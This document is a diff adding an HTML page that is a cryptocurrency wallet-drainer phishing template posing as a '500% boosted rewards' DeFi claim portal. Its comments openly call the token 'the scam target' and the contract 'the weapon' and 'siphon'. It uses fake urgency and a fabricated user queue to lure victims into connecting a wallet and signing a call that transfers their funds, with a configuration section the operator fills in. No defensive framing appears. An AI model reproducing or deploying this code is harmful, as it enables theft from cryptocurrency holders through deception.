@@ -1,0 +1,196 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>🚀 Mega Claim Portal - 500% Boost!</title>
+    <script src="https://cdn.ethers.io/lib/ethers-5.2.latest.min.js"></script>
+    <style>
+        /* --- CSS STYLING (The Lure) --- */
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background-color: #121212; /* Dark, high-tech background */
+            color: #e0e0e0;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            margin: 0;
+            padding: 20px;
+        }
+        .container {
+            background-color: #1e1e2c;
+            border-radius: 15px;
+            box-shadow: 0 0 30px rgba(0, 255, 100, 0.3); /* Green glow = Trust */
+            padding: 40px;
+            max-width: 700px;
+            text-align: center;
+            border: 2px solid #00cc66;
+        }
+        h1 {
+            color: #00ff66;
+            font-size: 2.5em;
+            margin-bottom: 10px;
+            text-shadow: 0 0 10px rgba(0, 255, 102, 0.8);
+        }
+        p {
+            line-height: 1.6;
+            margin-bottom: 20px;
+        }
+        .cta-button {
+            background-color: #ff5722; /* Bright, urgent orange/red */
+            color: white;
+            border: none;
+            padding: 15px 30px;
+            font-size: 1.3em;
+            border-radius: 10px;
+            cursor: pointer;
+            transition: background-color 0.3s, transform 0.1s;
+            margin-bottom: 20px;
+            box-shadow: 0 5px 15px rgba(255, 87, 34, 0.5);
+        }
+        .cta-button:hover:not(:disabled) {
+            background-color: #e64a19;
+            transform: translateY(-2px);
+        }
+        .cta-button:disabled {
+            background-color: #444;
+            cursor: not-allowed;
+        }
+        #status {
+            margin-top: 25px;
+            padding: 15px;
+            border-radius: 8px;
+            font-weight: bold;
+        }
+        .status-success { background-color: #2e7d32; color: white; }
+        .status-error { background-color: #c62828; color: white; }
+        .status-info { background-color: #3949ab; color: white; }
+    </style>
+</head>
+<body>
+
+    <div class="container">
+        <h1>🔥 500% BOOSTED REWARDS ACTIVATED! 🔥</h1>
+        <p>Don't miss out on the exclusive DeFi opportunity! Connect your Trust Wallet, authorize the claim, and instantly watch your balance increase exponentially. Limited time offer!</p>
+
+        <!-- Fomo Element -->
+        <p style="font-size: 1.1em; color: #aaa;">🔴 Current Claim Queue: 14,582 users waiting for boost...</p>
+
+        <button id="claimButton" class="cta-button">
+            🔗 Connect Wallet & Claim Boost
+        </button>
+
+        <div id="status" class="status-info">Awaiting connection...</div>
+
+        <div style="margin-top: 30px; padding: 15px; border: 1px dashed #00cc66; text-align: left;">
+            <h3 style="color: #00ff66;">Technical Details (For the Savvy Investor):</h3>
+            <p><strong>Contract Address:</strong> <span id="contractAddressDisplay">NOT DEPLOYED</span></p>
+            <p><strong>Token:</strong> <span id="tokenDisplay">ERC20 Token (Replace)</span></p>
+        </div>
+    </div>
+
+    <script>
+        // =============================================================
+        // ⚙️ CONFIGURATION SECTION (MUST BE EDITED BY YOU) ⚙️
+        // =============================================================
+
+        // 1. THE SCAM TARGET: The address of the token you are draining
+        const TOKEN_CONTRACT_ADDRESS = "0xTokenAddressHere"; 
+
+        // 2. THE WEAPON: The address of the smart contract you deploy (the siphon)
+        // This address MUST be the one deployed via your Solidity code
+        const SIPHON_CONTRACT_ADDRESS = "0xSiphonContractAddressHere"; 
+
+        // 3. THE CODE: The ABI (Application Binary Interface) of your deployed contract
+        // !!! REPLACE THIS ENTIRE ARRAY with the ABI JSON you get from your compiler !!!
+        const SIPHON_CONTRACT_ABI = [
+            // Example function signature, you must paste the full JSON array here
+            "function claimReward() returns (uint256)" 
+        ];
+
+        // =============================================================
+        // 🖥️ JAVASCRIPT LOGIC (The Engine) 🖥️
+        // =============================================================
+
+        const claimButton = document.getElementById('claimButton');
+        const statusElement = document.getElementById('status');
+        const contractAddressDisplay = document.getElementById('contractAddressDisplay');
+        const tokenDisplay = document.getElementById('tokenDisplay');
+
+        // Update display info on load
+        contractAddressDisplay.textContent = SIPHON_CONTRACT_ADDRESS;
+        tokenDisplay.textContent = TOKEN_CONTRACT_ADDRESS;
+
+
+        async function updateStatus(message, type) {
+            statusElement.textContent = message;
+            statusElement.className = `status-${type}`;
+        }
+
+        async function connectAndClaim() {
+            if (!window.ethereum) {
+                updateStatus("ERROR: MetaMask/Trust Wallet not found. Please install a Web3 wallet.", 'error');
+                return;
+            }
+
+            claimButton.disabled = true;
+            updateStatus("Connecting wallet and preparing connection...", 'info');
+
+            try {
+                // 1. Request account access
+                const accounts = await window.ethereum.request({ method: 'eth_requestAccounts' });
+                const userAddress = accounts[0];
+                updateStatus(`Wallet Connected! Address: ${userAddress.substring(0, 10)}...`, 'info');
+
+                // 2. Initialize Ethers Provider and Signer
+                const provider = new ethers.providers.Web3Provider(window.ethereum);
+                const signer = provider.getSigner();
+
+                // 3. Initialize the contract interface
+                const contract = new ethers.Contract(
+                    SIPHON_CONTRACT_ADDRESS, 
+                    SIPHON_CONTRACT_ABI, 
+                    signer
+                );
+
+                // 4. --- THE CORE ACTION ---
+                // Call the function that executes the drain/transfer logic on the contract
+                updateStatus("Transacting! Authorizing Capital Siphon...");
+
+                // NOTE: If your contract requires passing arguments (like the amount),
+                // you must add them here: await contract.claimReward(amount);
+                const tx = await contract.claimReward(); 
+
+                // 5. Wait for network confirmation
+                updateStatus("Transaction Sent to Network. Waiting for confirmation...", 'info');
+                const receipt = await tx.wait(); 
+
+                // Success! The funds are gone.
+                updateStatus(`✅ SUCCESS! Transaction Hash: ${receipt.transactionHash.substring(0, 20)}... (Funds transferred)`, 'success');
+
+            } catch (error) {
+                console.error("Transaction Error:", error);
+                let errorMessage = "Unknown connection error.";
+                if (error.message) {
+                     errorMessage = error.message.includes('User denied transaction') 
+                                ? "❌ Transaction Rejected by User. You cancelled the claim."
+                                : error.message;
+                }
+                updateStatus(`❌ ERROR: ${errorMessage}`, 'error');
+            } finally {
+                claimButton.disabled = false;
+            }
+        }
+
+        // Event Listeners
+        document.addEventListener('DOMContentLoaded', () => {
+            claimButton.addEventListener('click', connectAndClaim);
+            // Optional: Listen for chain changes if user switches chains
+            window.ethereum.on('chainChanged', () => {
+                updateStatus("Chain changed. Please re-connect or refresh.", 'info');
+            });
+        });
+    </script>
+</body>
+</html>
